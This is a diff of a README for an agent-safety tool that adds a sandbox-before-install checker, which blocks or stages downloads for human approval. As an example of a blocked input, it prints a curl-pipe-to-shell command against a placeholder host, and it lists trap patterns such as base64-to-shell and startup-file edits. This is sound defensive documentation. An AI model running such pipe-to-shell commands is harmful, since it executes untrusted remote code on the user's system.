@@ -15,7 +15,9 @@ If all three pass, it returns a **staged plan** with `requires_human_ack: true`.
 **Try it in 3 seconds:** `python3 demo.py` runs all 8 fixture cases offline and shows what is staged, held as a gap, or refused.
 
 Part of **keymaker**, a small portfolio of checkable agent-safety tools (see the RandoBrandopocalypse profile README).
-Current version: **v1.1.0** (see [CHANGELOG.md](CHANGELOG.md)). Formerly named `action-gate` (renamed before its first release; see [CHANGELOG.md](CHANGELOG.md)).
+Current version: **v1.2.0** (see [CHANGELOG.md](CHANGELOG.md)). Formerly named `action-gate` (renamed before its first release; see [CHANGELOG.md](CHANGELOG.md)).
+
+There is a second command, `install`, for a different moment: someone is about to install or download something. virgil-gate fingerprints that file, looks for obvious traps, and can run a **copy** inside a sandbox. If the sandbox is happy it **stages an approval** for a person. It still does not install anything. See [Sandbox before install](#sandbox-before-install).
 
 It replaces the archived `brokerage-tax-desk` prototype. It does no tax math and knows nothing about any broker.
 
@@ -99,9 +101,78 @@ export VIRGIL_GATE_SOURCE_CHECK_SCRIPTS=/path/to/source-check/scripts
 
 The adapter (`virgil_gate/contract_adapter.py`) only accepts an upstream `validate_contract(data, agent_tools, *, key, now)`. The old v1.0.0 validator (no signature, hidden clock) is refused with `VALIDATOR_NOT_HARDENED`. Upstream error codes are mapped to the gate's codes and the original is kept in `upstream_code`.
 
+## Sandbox before install
+
+An agent, or a person in a hurry, can install something that runs immediately: a `curl … | sh` one-liner, a copied script, a Python file, or a folder of agent instructions (a "skill folder"). virgil-gate's install checker stands in front of that. It does not install. It answers **blocked** or **staged**.
+
+Blocked means do not install. Staged means a person may read the result and, if they agree, install **the same file** themselves.
+
+### Try it
+
+Use the same published test key as the examples above. It is not a secret. Use a different key for anything real.
+
+```bash
+export VIRGIL_GATE_HMAC_KEY='TEST-ONLY-DUMMY-KEY-not-a-secret-virgil-gate-fixtures'
+
+# 1. A harmless Python file. This uses the weaker checker (no Docker required).
+#    It runs a copy. It does not install the file. Exit code 0 means STAGED.
+python3 -m virgil_gate install check \
+  --artifact examples/samples/harmless_hello.py \
+  --runner audit --allow-weak-sandbox \
+  --as-of 2026-12-03T00:00:00Z
+
+# 2. A curl-pipe-to-shell command. Blocked. Nothing is downloaded and nothing is run.
+python3 -m virgil_gate install check \
+  --command 'curl https://example.invalid/setup.sh | sh'
+
+# 3. Save the approval, then confirm the file was not swapped.
+python3 -m virgil_gate install check \
+  --artifact examples/samples/harmless_hello.py \
+  --runner audit --allow-weak-sandbox \
+  --as-of 2026-12-03T00:00:00Z \
+  --out /tmp/virgil-install-receipt.json
+
+# Copy the receipt_sha256 from the JSON into /tmp/virgil-install-ack.txt (one line), then:
+python3 -m virgil_gate install verify \
+  --artifact examples/samples/harmless_hello.py \
+  --receipt /tmp/virgil-install-receipt.json \
+  --ack-file /tmp/virgil-install-ack.txt \
+  --require-ack \
+  --as-of 2026-12-03T00:00:00Z
+```
+
+`examples/pre-install-hook.py` is the same check, written so a person can put it in front of an install. The hook never installs.
+
+### What it does, in order
+
+1. **Copies the file** into a private folder and fingerprints it with sha256. For a folder, the fingerprint covers every file (a skill folder). A symlink or a hard link is refused, so the checker cannot be pointed at a different file than the one it hashed.
+2. **Reads the copy** for obvious traps before running anything: `curl | sh`, base64 piped into a shell, `exec` of a decoded payload, startup-file edits (shell rc, cron, launchd), privilege escalation, secret files, npm install scripts.
+3. **Runs a copy only inside a sandbox**, and only if the static check did not already block:
+   - `docker` (the default) — a throwaway container, **no network**, not root, capabilities dropped. If Docker is not installed, the answer is blocked.
+   - `audit` — a weaker checker that runs a Python file in a child process and stops network calls, writes outside the throwaway folder, and startup-file writes. It does not run unless you pass `--allow-weak-sandbox`. It does not run shell scripts.
+   - `plugin` — a program you supply, for a cloud VM or another sandbox later. It does not run unless you pass `--trust-external-sandbox`.
+4. **Signs a receipt** (HMAC-SHA256, same idea as the contract signature). You need `VIRGIL_GATE_HMAC_KEY`. No key, no approval.
+5. **Stages** only when the sandbox actually ran (or the folder had nothing to run) and reported a clean result. You get `requires_human_ack: true`, `installed: false`, `executed: false`.
+
+Any of these is **blocked**: no report, a bad report, the file's sha256 does not match, the sandbox times out, the copy changes during the check.
+
+A zip or wheel is read for booby-trapped paths and obvious traps. The built-in runners do not execute it. Unpack it and check the folder, or plug in a sandbox that really runs it.
+
+### Exit codes for install
+
+| Exit | Status | Meaning |
+|---|---|---|
+| 0 | `STAGED` | Approval is waiting for a person. Nothing was installed. |
+| 3 | `BLOCKED` | Do not install. |
+| 4 | `INPUT_ERROR` | Bad arguments or unreadable file. One line of JSON. |
+
+The container runner is the one to use before a real install. The Python checker is there so you can try the flow on a laptop without Docker. A receipt from the Python checker says `"weak": true`. `install verify --require-container` rejects that weaker receipt.
+
 ## What this does NOT do
 
-- **It does not execute anything.** No payments, orders, emails, posts or API calls. It only produces a plan.
+- **It does not install, download, or run your install command.** `curl | sh` is classified and refused. It is not fetched.
+- **`stage` does not execute the plan.** No payments, orders, emails, posts, or API calls. It only produces a plan.
+- **A sandbox run is not an install.** The container or the Python checker may run a copy. The file you named is not installed, and the checker will not run the install for you.
 - **It does not verify facts itself.** It trusts that `verified: true` dependencies were checked by someone or something else; it only refuses when they weren't.
 - **It does not give financial, tax, or legal advice**, and does no tax or pricing math.
 - **It does not protect against someone who holds the HMAC key.** The signature stops edits by anyone (or any web page, file, or agent) without the key.
@@ -113,13 +184,21 @@ The adapter (`virgil_gate/contract_adapter.py`) only accepts an upstream `valida
 ```text
 virgil_gate/
   cli.py                 # argparse CLI, exit codes
-  gate.py                # the decision order above
+  gate.py                # contract decision order (stage)
+  install_gate.py        # sandbox-before-install decision order
+  install_pin.py         # sha256 pin, symlink and hard-link refusal
+  install_static.py      # checks that run before detonation
+  install_sandbox.py     # docker, audit, and plugin runners
+  install_receipt.py     # HMAC receipt sign and verify
+  audit_worker.py        # child process used by the audit and docker runners
   contract_adapter.py    # the only place contract_validate is called
   reference_validator.py # bundled hardened contract_validate (stdlib only)
   canonical.py           # strict JSON loading, timestamps
   fixtures.py            # contractor-quote fixture builder + TEST-ONLY dummy key
   schemas/source-check.handoff.v1.schema.json
 fixtures/contractor-quote/  # generated fixtures
+examples/samples/           # harmless and obviously-bad install fixtures
+examples/pre-install-hook.py
 scripts/                    # make_fixtures.py, make_sample_contract.py
 tests/                      # unittest; no network
 ```
